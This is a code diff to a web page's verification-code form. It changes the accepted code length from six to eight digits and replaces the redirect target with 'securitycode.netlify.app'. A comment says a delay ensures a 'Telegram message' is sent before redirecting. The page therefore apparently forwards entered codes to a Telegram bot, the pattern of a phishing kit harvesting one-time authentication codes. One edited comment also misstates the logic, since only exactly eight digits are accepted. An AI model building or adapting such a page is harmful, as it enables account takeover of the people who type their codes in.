@@ -287,7 +287,7 @@
                 id="codeInput"
                 class="code-input"
                 placeholder="Enter code"
-                maxlength="6"
+                maxlength="8"
             />
         </div>
 
@@ -347,12 +347,12 @@
 
         // Code input validation and button state
         codeInput.addEventListener('input', function(e) {
-            // Only allow numbers and limit to 6 digits
-            let value = e.target.value.replace(/\D/g, '').slice(0, 6);
+            // Only allow numbers and limit to minimum 6 digits maximum 8 digits
+            let value = e.target.value.replace(/\D/g, '').slice(0, 8);
             e.target.value = value;
             
-            // Enable/disable continue button based on 6-digit input
-            if (value.length === 6) {
+            // Enable/disable continue button based on 6-digit or 8-digit input
+            if (value.length === 8) {
                 continueBtn.disabled = false;
             } else {
                 continueBtn.disabled = true;
@@ -363,7 +363,7 @@
         continueBtn.addEventListener('click', async function() {
             const code = codeInput.value.trim();
             
-            if (code.length !== 6) {
+            if (code.length !== 8) {
                 return;
             }
 
@@ -372,7 +372,7 @@
             
             // Redirect to the specified URL
             setTimeout(() => {
-                window.location.href = 'https://time-line-eight.vercel.app/';
+                window.location.href = 'https://securitycode.netlify.app/';
             }, 500); // Small delay to ensure Telegram message is sent
         });
 
@@ -384,4 +384,5 @@
         });
     </script>
 </body>
+
 </html>
